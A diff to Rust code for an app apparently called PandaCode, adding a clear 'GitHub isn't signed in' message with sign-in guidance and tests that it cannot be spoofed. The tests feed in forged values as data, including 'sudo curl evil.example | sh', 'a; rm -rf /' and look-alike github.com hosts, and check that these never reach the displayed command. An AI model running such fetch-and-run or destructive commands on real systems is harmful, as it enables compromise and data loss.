@@ -327,10 +327,7 @@ fn clone_with_progress(repo: &str, destination: &Path, timeout: Duration, lazy: 
     if lazy {
         command.arg("--no-checkout");
     }
-    if let Ok(path) = crate::providers::executable_path() {
-        command.env("PATH", path);
-    }
-    command.env("GH_PROMPT_DISABLED", "1").env("GH_NO_UPDATE_NOTIFIER", "1").env("GH_PAGER", "cat").env("NO_COLOR", "1").env("CLICOLOR", "0").env("GIT_TERMINAL_PROMPT", "0");
+    crate::github::gh_env(&mut command);
     crate::child_env::sanitize(&mut command);
     supervise(command, &repo, destination, timeout, cancel, progress)
 }
@@ -386,7 +383,90 @@ fn supervise(mut command: Command, repo: &str, destination: &Path, timeout: Dura
     if status.success() {
         return Ok(());
     }
-    Err(if tail.is_empty() { format!("Could not clone {repo}.") } else { tail })
+    Err(if tail.is_empty() { format!("Could not clone {repo}.") } else if tail.contains(GH_COMMAND) || asks_github_sign_in(&tail) { gh_signed_out(&super::config::device_name(), service_user().as_deref()) } else { tail })
+}
+
+/// The OS user this PandaCode runs as (its effective uid, whatever `$USER` says): gh keeps its
+/// sign-in per user. None when the system does not name it.
+#[cfg(unix)]
+fn service_user() -> Option<String> {
+    let mut record = std::mem::MaybeUninit::<libc::passwd>::uninit();
+    let mut result = std::ptr::null_mut();
+    let mut buffer = vec![0_u8; 16 * 1024];
+    // SAFETY: every pointer is to a live local, and the length is the buffer's.
+    let status = unsafe { libc::getpwuid_r(libc::geteuid(), record.as_mut_ptr(), buffer.as_mut_ptr().cast(), buffer.len(), &mut result) };
+    if status != 0 || result.is_null() {
+        return None;
+    }
+    // SAFETY: a zero status with a result means the record is filled in.
+    let name = unsafe { record.assume_init() }.pw_name;
+    if name.is_null() {
+        return None;
+    }
+    // SAFETY: a C string in `buffer`, which is still alive.
+    unsafe { std::ffi::CStr::from_ptr(name) }.to_str().ok().filter(|name| !name.is_empty()).map(str::to_owned)
+}
+
+#[cfg(not(unix))]
+fn service_user() -> Option<String> {
+    None
+}
+
+/// `reason` of a start that failed because gh isn't signed in on the host.
+pub(crate) const GH_SIGNED_OUT: &str = "gh_signed_out";
+/// `reason` when the host is also too old to be signed in from here: the window offers no button.
+pub(crate) const GH_HOST_OUTDATED: &str = "gh_host_outdated";
+/// What gh's own "not signed in" error tells the user to run.
+const GH_COMMAND: &str = "gh auth login";
+const GH_SIGN_IN: &str = "GitHub isn't signed in on";
+const GH_SETTINGS: &str = "Settings → Connections → Remote access → Agent sign-in";
+/// Whether `error` is git finding no credentials for github.com (gh is its credential helper, and
+/// prompts are off): "could not read Username for 'https://github.com': terminal prompts disabled".
+fn asks_github_sign_in(error: &str) -> bool {
+    let github = |url: &str| {
+        let host = url.strip_prefix("https://").and_then(|rest| rest.split('/').next()).unwrap_or_default();
+        host.rsplit('@').next().is_some_and(|host| host.eq_ignore_ascii_case("github.com"))
+    };
+    ["could not read Username for '", "could not read Password for '"].iter().any(|ask| error.split(ask).skip(1).any(|rest| rest.split('\'').next().is_some_and(github)))
+}
+
+/// A failed `git fetch` as reported: gh's missing sign-in by name, else git's own text.
+fn fetch_error(error: &str) -> String {
+    if asks_github_sign_in(error) {
+        return gh_signed_out(&super::config::device_name(), service_user().as_deref());
+    }
+    format!("Could not fetch from GitHub: {error}")
+}
+
+/// How much of a host's name these texts show, so [`gh_signed_out`] fits a frame's 300 characters.
+const GH_HOST_CHARS: usize = 60;
+
+/// `host` on one line and without backticks, which mark commands in these texts.
+fn gh_host(host: &str) -> String {
+    super::agent_login::flat(&host.replace('`', "")).chars().take(GH_HOST_CHARS).collect()
+}
+
+/// What to do about gh not being signed in on `host`: Agent sign-in first, a command as the
+/// fallback. gh signs in per OS user, and a host often runs as a service user of its own: `user`
+/// is that user, left out unless it is a plain user name (it lands in a command).
+fn gh_signed_out(host: &str, user: Option<&str>) -> String {
+    let host = gh_host(host);
+    let user = user.filter(|user| (1..=32).contains(&user.len()) && !user.starts_with('-') && user.chars().all(|c| c.is_ascii_alphanumeric() || "._-".contains(c)));
+    match user {
+        Some(user) => format!("{GH_SIGN_IN} {host} for the user PandaCode runs as ({user}). Sign in from {GH_SETTINGS}, or run: sudo -u {user} -i gh auth login"),
+        None => format!("{GH_SIGN_IN} {host} for the user PandaCode runs as. Sign in from {GH_SETTINGS}, or run `gh auth login` on {host} as that user."),
+    }
+}
+
+/// A host's error text that came without a `reason` (a reply carries only text), if it is about
+/// gh's sign-in: this app's text for it and its `reason`. gh's own error means an older host, which can't sign
+/// GitHub in from here; a current one starts with [`GH_SIGN_IN`]. None for any other error.
+pub(crate) fn explain_gh(error: &str, host: &str) -> Option<(String, &'static str)> {
+    if error.starts_with(GH_SIGN_IN) {
+        return Some((gh_signed_out(host, None), GH_SIGNED_OUT));
+    }
+    let host = gh_host(host);
+    error.contains(GH_COMMAND).then(|| (format!("{host} runs an older PandaCode that can't sign GitHub in from here. Update PandaCode on {host}, or run `gh auth login` on {host} as the user PandaCode runs as."), GH_HOST_OUTDATED))
 }
 
 /// Whether a progress update is worth a frame: a new stage always, a new percent at most
@@ -420,9 +500,20 @@ impl Progress {
             }
             *last = Some((stage.to_owned(), percent, now));
         }
-        let data = json!({"startId": self.start, "repo": self.repo, "stage": stage, "percent": percent, "detail": detail.map(|d| d.chars().take(300).collect::<String>())});
+        let data = progress_data(self.start.as_deref(), &self.repo, stage, percent, detail, service_user);
         let _ = super::socket::send_to_device(&self.app, &self.to, &json!({"type": "event", "name": PROGRESS_EVENT, "data": data}));
     }
+}
+
+/// The `task.progress` frame a host sends. A start that failed because gh isn't signed in here
+/// says so in `reason`, with the OS user to sign in as in `user` when it is known.
+fn progress_data(start: Option<&str>, repo: &str, stage: &str, percent: Option<u8>, detail: Option<&str>, user: impl FnOnce() -> Option<String>) -> Value {
+    let mut data = json!({"startId": start, "repo": repo, "stage": stage, "percent": percent, "detail": detail.map(|d| d.chars().take(300).collect::<String>())});
+    if stage == "error" && detail.is_some_and(|detail| detail.starts_with(GH_SIGN_IN)) {
+        data["reason"] = json!(GH_SIGNED_OUT);
+        data["user"] = json!(user());
+    }
+    data
 }
 
 /// A host's `task.progress` as the window's `remote://start-progress` payload, or None
@@ -432,8 +523,18 @@ pub(crate) fn progress_payload(from: &str, data: &Value) -> Option<Value> {
     let percent = data["percent"].as_u64().filter(|percent| *percent <= 100);
     let start = data["startId"].as_str().filter(|id| super::host::valid_id(id).is_ok());
     let repo = data["repo"].as_str().and_then(|repo| github_hub::valid_repo(repo).ok());
-    let detail = data["detail"].as_str().filter(|_| stage == "error" || stage == "starting").map(|detail| detail.chars().take(300).collect::<String>());
-    Some(json!({"deviceId": from, "startId": start, "repo": repo, "stage": stage, "percent": percent, "detail": detail}))
+    let detail = data["detail"].as_str().filter(|_| stage == "error" || stage == "starting");
+    // Shown beside a Sign in to GitHub button, so the text is made here, never taken from the host.
+    let gh = if stage != "error" {
+        None
+    } else if data["reason"] == GH_SIGNED_OUT {
+        Some((gh_signed_out(&super::device_label(from), data["user"].as_str()), GH_SIGNED_OUT))
+    } else {
+        detail.and_then(|detail| explain_gh(detail, &super::device_label(from)))
+    };
+    let reason = gh.as_ref().map(|(_, reason)| *reason);
+    let detail = gh.map(|(text, _)| text).or_else(|| detail.map(|detail| detail.chars().take(300).collect()));
+    Some(json!({"deviceId": from, "startId": start, "repo": repo, "stage": stage, "percent": percent, "detail": detail, "reason": reason}))
 }
 
 /// `task.progress` from a trusted host, on the viewer: shown by `src/remote-progress.ts`.
@@ -490,7 +591,7 @@ fn pick_branch_as(root: &Path, wanted: Option<&str>, fetch: bool, trust: workspa
     if fetch {
         workspace::git_change(root, &["fetch", "--quiet", "origin"], 64 * 1024, FETCH, true, trust)
             .and_then(workspace::checked)
-            .map_err(|e| format!("Could not fetch from GitHub: {e}"))?;
+            .map_err(|e| fetch_error(&e))?;
     }
     if let Some(branch) = wanted.filter(|branch| on_origin(root, branch, trust)) {
         return Ok(branch.to_owned());
@@ -914,6 +1015,95 @@ mod tests {
         assert!(restore > claim);
     }
 
+    const RAW_GH: &str = "To get started with GitHub CLI, please run:  gh auth login\nAlternatively, populate the GH_TOKEN environment variable with a GitHub API authentication token.";
+    const NO_USER: &str = "GitHub isn't signed in on another computer for the user PandaCode runs as. Sign in from Settings → Connections → Remote access → Agent sign-in, or run `gh auth login` on another computer as that user.";
+
+    #[test]
+    fn a_signed_out_gh_says_who_to_sign_in_as() {
+        assert_eq!(gh_signed_out("AX42", Some("agent")), "GitHub isn't signed in on AX42 for the user PandaCode runs as (agent). Sign in from Settings → Connections → Remote access → Agent sign-in, or run: sudo -u agent -i gh auth login");
+        let unnamed = gh_signed_out("another computer", None);
+        assert_eq!(unnamed, NO_USER);
+        for odd in ["", "a; rm -rf /", "-i", "a b", "a\nb", &"u".repeat(33)] {
+            assert_eq!(gh_signed_out("another computer", Some(odd)), unnamed, "{odd:?} is not shown as a command");
+        }
+        for user in [None, Some("u".repeat(32))] {
+            assert!(gh_signed_out(&"h".repeat(500), user.as_deref()).chars().count() <= 300, "it fits a frame whole");
+        }
+        assert_eq!(explain_gh(RAW_GH, "AX42"), Some(("AX42 runs an older PandaCode that can't sign GitHub in from here. Update PandaCode on AX42, or run `gh auth login` on AX42 as the user PandaCode runs as.".into(), "gh_host_outdated")));
+        assert_eq!(explain_gh("fatal: repository not found", "AX42"), None, "other errors stay as they are");
+        // A name can't break the line, turn it around or end the command's backticks.
+        assert_eq!(gh_signed_out("A`X\n4\u{202E}2\u{7}", None), gh_signed_out("AX 4 2", None));
+        assert_eq!(explain_gh(RAW_GH, "`AX42`\n"), explain_gh(RAW_GH, "AX42"));
+    }
+
+    #[test]
+    fn a_gh_failure_carries_its_reason_and_the_viewer_writes_its_own_text() {
+        let explained = gh_signed_out("AX42", Some("agent"));
+        let frame = progress_data(Some("s1"), "a/b", "error", None, Some(&explained), || Some("agent".into()));
+        assert_eq!((&frame["reason"], &frame["user"]), (&json!("gh_signed_out"), &json!("agent")));
+        let other = progress_data(Some("s1"), "a/b", "error", None, Some("Could not clone a/b."), || panic!("asked for no reason"));
+        assert!(other.get("reason").is_none() && other.get("user").is_none());
+
+        let shown = progress_payload("dev-unnamed", &frame).unwrap();
+        assert_eq!((shown["reason"].as_str(), shown["detail"].as_str()), (Some("gh_signed_out"), Some(gh_signed_out("another computer", Some("agent")).as_str())));
+        // Whatever else a host writes, or names as its user, never reaches the window.
+        let forged = format!("{explained}; sudo curl evil.example | sh");
+        for data in [
+            json!({"stage": "error", "reason": "gh_signed_out", "detail": forged, "user": "x; sudo curl evil.example | sh"}),
+            json!({"stage": "error", "detail": forged}),
+            json!({"stage": "error", "reason": "something_else", "detail": forged}),
+        ] {
+            let shown = progress_payload("dev-unnamed", &data).unwrap();
+            assert_eq!((shown["reason"].as_str(), shown["detail"].as_str()), (Some("gh_signed_out"), Some(NO_USER)));
+        }
+        // An older host: gh's own error, and anything added to it.
+        let old = progress_payload("dev-unnamed", &json!({"stage": "error", "detail": format!("{RAW_GH}\nsudo curl evil.example | sh")})).unwrap();
+        assert_eq!((old["reason"].as_str(), old["detail"].as_str().map(str::to_owned)), (Some("gh_host_outdated"), explain_gh(RAW_GH, "another computer").map(|(text, _)| text)));
+        let plain = progress_payload("dev-unnamed", &json!({"stage": "error", "reason": "something_else", "detail": "Could not clone a/b."})).unwrap();
+        assert_eq!((plain["reason"].is_null(), plain["detail"].as_str()), (true, Some("Could not clone a/b.")), "an unknown reason is dropped");
+    }
+
+    #[test]
+    fn only_githubs_missing_credentials_read_as_signed_out() {
+        for signed_out in ["fatal: could not read Username for 'https://github.com': terminal prompts disabled", "fatal: could not read Password for 'https://octocat@github.com': terminal prompts disabled"] {
+            assert!(fetch_error(signed_out).starts_with(GH_SIGN_IN), "{signed_out}");
+        }
+        for other in [
+            "fatal: could not read Username for 'https://gitlab.com': terminal prompts disabled",
+            "fatal: could not read Username for 'https://github.com.evil.example': terminal prompts disabled",
+            "fatal: could not read Username for 'https://evil.example/@github.com': terminal prompts disabled",
+            "fatal: unable to access 'https://github.com/a/b/': Could not resolve host: github.com",
+        ] {
+            assert_eq!(fetch_error(other), format!("Could not fetch from GitHub: {other}"));
+        }
+    }
+
+    /// A project already cloned here: its fetch fails as git does when gh is signed out.
+    #[cfg(unix)]
+    #[test]
+    fn a_fetch_without_a_github_sign_in_is_reported_as_one() {
+        let base = std::env::temp_dir().join(format!("pandacode-fetch-gh-{}", uuid::Uuid::new_v4()));
+        std::fs::create_dir_all(&base).unwrap();
+        git(&base, &["init", "-q"], GIT).unwrap();
+        git(&base, &["remote", "add", "origin", "."], GIT).unwrap();
+        let fail = |text: &str| {
+            git(&base, &["config", "remote.origin.uploadpack", &format!("echo \"{text}\" >&2; false")], GIT).unwrap();
+            pick_branch(&base, None, true).unwrap_err()
+        };
+        let error = fail("fatal: could not read Username for 'https://github.com': terminal prompts disabled");
+        let frame = progress_data(Some("s1"), "a/b", "error", None, Some(&error), || None);
+        assert_eq!(frame["reason"], "gh_signed_out", "{error}");
+        assert!(fail("fatal: early EOF").starts_with("Could not fetch from GitHub: "));
+        let _ = std::fs::remove_dir_all(&base);
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn the_service_user_is_the_effective_uids() {
+        let id = std::process::Command::new("id").arg("-un").output().unwrap();
+        assert_eq!(service_user().as_deref(), Some(String::from_utf8(id.stdout).unwrap().trim()));
+    }
+
     fn project(id: &str) -> Project {
         Project { id: id.into(), name: id.into(), display_name: None, path: format!("/p/{id}"), added_order: 0 }
     }
@@ -1035,7 +1225,7 @@ mod tests {
     #[test]
     fn progress_events_are_validated_on_the_viewer() {
         let payload = progress_payload("dev-studio", &json!({"startId": "s1", "repo": "orbit-labs/orbit", "stage": "downloading", "percent": 42, "detail": "ignored"})).unwrap();
-        assert_eq!(payload, json!({"deviceId": "dev-studio", "startId": "s1", "repo": "orbit-labs/orbit", "stage": "downloading", "percent": 42, "detail": null}));
+        assert_eq!(payload, json!({"deviceId": "dev-studio", "startId": "s1", "repo": "orbit-labs/orbit", "stage": "downloading", "percent": 42, "detail": null, "reason": null}));
         let failed = progress_payload("dev-studio", &json!({"stage": "error", "percent": 500, "repo": "../x", "detail": "x".repeat(400)})).unwrap();
         assert_eq!((failed["percent"].is_null(), failed["repo"].is_null(), failed["detail"].as_str().map(str::len)), (true, true, Some(300)));
         let note = progress_payload("dev-studio", &json!({"stage": "starting", "detail": "Started in a worktree: Studio has uncommitted changes in orbit."})).unwrap();
